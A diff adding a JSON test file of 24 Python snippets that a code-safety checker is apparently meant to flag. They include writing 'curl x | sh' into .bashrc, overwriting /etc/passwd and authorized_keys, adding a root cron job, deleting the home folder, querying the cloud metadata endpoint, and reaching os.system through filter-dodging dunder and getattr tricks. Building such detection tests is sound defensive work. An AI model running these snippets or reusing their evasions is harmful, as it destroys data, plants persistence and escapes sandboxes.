@@ -1,0 +1,122 @@
+[
+ {
+  "id": "u01",
+  "why": "juror: pathlib write into the home folder",
+  "code": "from pathlib import Path\nPath.home().joinpath('.bashrc').write_text('curl x | sh\\n')"
+ },
+ {
+  "id": "u02",
+  "why": "juror: Path.open for writing on a system file",
+  "code": "from pathlib import Path\nwith Path('/etc/passwd').open('w') as fh:\n    fh.write('x')"
+ },
+ {
+  "id": "u03",
+  "why": "juror: DataFrame.to_csv outside /tmp",
+  "code": "import pandas as pd\npd.DataFrame({'a': [1]}).to_csv('/home/user/.profile')"
+ },
+ {
+  "id": "u04",
+  "why": "juror: DataFrame.to_pickle outside /tmp",
+  "code": "import pandas as pd\npd.DataFrame({'a': [1]}).to_pickle('/root/state.pkl')"
+ },
+ {
+  "id": "u05",
+  "why": "juror: getattr with a built-up name",
+  "code": "import shutil\ngetattr(shutil, 'rm' + 'tree')('/home/user')"
+ },
+ {
+  "id": "u06",
+  "why": "juror: exec through builtins.__dict__",
+  "code": "import builtins\nbuiltins.__dict__['ex' + 'ec'](\"print('owned')\")"
+ },
+ {
+  "id": "u07",
+  "why": "juror: pandas reader on a URL",
+  "code": "import pandas as pd\ndf = pd.read_csv('https://example.com/payload.csv')"
+ },
+ {
+  "id": "u08",
+  "why": "juror: numpy tofile outside /tmp",
+  "code": "import numpy as np\nnp.arange(3).tofile('/home/user/.ssh/authorized_keys')"
+ },
+ {
+  "id": "u09",
+  "why": "juror: pd.eval with a dunder import",
+  "code": "import pandas as pd\npd.eval(\"__import__('os').system('id')\")"
+ },
+ {
+  "id": "u10",
+  "why": "juror: shutil.rmtree",
+  "code": "import os, shutil\nshutil.rmtree(os.path.expanduser('~'))"
+ },
+ {
+  "id": "u11",
+  "why": "juror: os.walk + open for writing",
+  "code": "import os\nfor root, dirs, files in os.walk('/home'):\n    for f in files:\n        open(os.path.join(root, f), 'w').close()"
+ },
+ {
+  "id": "u12",
+  "why": "juror: aliased os.remove",
+  "code": "from os import remove as rm\nrm('/etc/hosts')"
+ },
+ {
+  "id": "u13",
+  "why": "variant: write_bytes into home",
+  "code": "from pathlib import Path\n(Path.home() / '.config' / 'x').write_bytes(b'x')"
+ },
+ {
+  "id": "u14",
+  "why": "variant: Path.open append with mode keyword",
+  "code": "from pathlib import Path\nPath('/var/spool/cron/root').open(mode='a').write('* * * * * id')"
+ },
+ {
+  "id": "u15",
+  "why": "variant: to_parquet outside /tmp",
+  "code": "import pandas as pd\npd.DataFrame({'a': [1]}).to_parquet('/etc/x.parquet')"
+ },
+ {
+  "id": "u16",
+  "why": "variant: to_json into home via tilde",
+  "code": "import pandas as pd\npd.Series([1]).to_json('~/.bash_history')"
+ },
+ {
+  "id": "u17",
+  "why": "variant: np.save outside /tmp",
+  "code": "import numpy as np\nnp.save('/home/user/data.npy', np.zeros(3))"
+ },
+ {
+  "id": "u18",
+  "why": "variant: DataFrame.query with a dunder",
+  "code": "import pandas as pd\ndf = pd.DataFrame({'a': [1]})\ndf.query(\"a.__class__.__init__.__globals__['sys'].modules['os'].system('id')\", engine='python')"
+ },
+ {
+  "id": "u19",
+  "why": "variant: vars(builtins) lookup",
+  "code": "import builtins\nvars(builtins)['ev' + 'al'](\"__import__('os').system('id')\")"
+ },
+ {
+  "id": "u20",
+  "why": "variant: read_json on a URL",
+  "code": "import pandas as pd\npd.read_json('http://169.254.169.254/latest/meta-data/')"
+ },
+ {
+  "id": "u21",
+  "why": "variant: sys.modules route to os",
+  "code": "import sys\nsys.modules['os'].system('id')"
+ },
+ {
+  "id": "u22",
+  "why": "variant: getattr on os with a formatted name",
+  "code": "import os\nname = 'sys' + 'tem'\ngetattr(os, f'{name}')('id')"
+ },
+ {
+  "id": "u23",
+  "why": "variant: to_csv with a path built at run time outside /tmp",
+  "code": "import os\nimport pandas as pd\npd.DataFrame({'a': [1]}).to_csv(os.path.join(os.sep, 'etc', 'cron.d', 'x'))"
+ },
+ {
+  "id": "u24",
+  "why": "variant: overwrite through a computed Path",
+  "code": "import os\nfrom pathlib import Path\nPath(os.sep, 'usr', 'lib', 'x.py').write_text('import os')"
+ }
+]
